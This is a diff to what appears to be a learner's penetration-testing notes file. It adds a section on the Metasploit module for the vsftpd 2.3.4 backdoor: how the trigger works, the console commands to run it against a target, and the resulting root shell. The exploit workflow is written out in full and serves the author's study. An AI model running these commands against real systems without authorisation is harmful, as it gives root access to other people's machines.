@@ -3012,7 +3012,26 @@ DEPRECATED PROTOCOL VERSIONS
 SSLv3    → vulnerable to POODLE (CVE-2014-3566)
 TLSv1.0  → vulnerable to BEAST, deprecated by PCI-DSS
 Finding both = report as "service supports deprecated TLS/SSL versions"
-   
+ 
+======================================================== 
+METASPLOIT — VSFTPD 2.3.4 BACKDOOR EXPLOIT [11/28/2026]
+========================================================
+MODULE: exploit/unix/ftp/vsftpd_234_backdoor
+MECHANISM: malicious code injected into vsftpd 2.3.4 source (2011
+           supply chain compromise). Username containing ":)" 
+           triggers backdoor, opens root shell listener on port 6200.
+NO PAYLOAD NEEDED: cmd/unix/interact — exploit IS the access method,
+                   not a delivery mechanism for a separate payload
+NO CHECK SUPPORT: module can't verify vulnerability before exploiting
+
+WORKFLOW:
+msf > search vsftpd
+msf > use exploit/unix/ftp/vsftpd_234_backdoor
+msf exploit(...) > set RHOSTS TARGET
+msf exploit(...) > run
+
+RESULT: instant root shell — uid=0(root) gid=0(root)
+First live Metasploit exploitation completed successfully.   
                                                                      
 ======================================================
 THINGS I STILL NEED TO PRACTICE
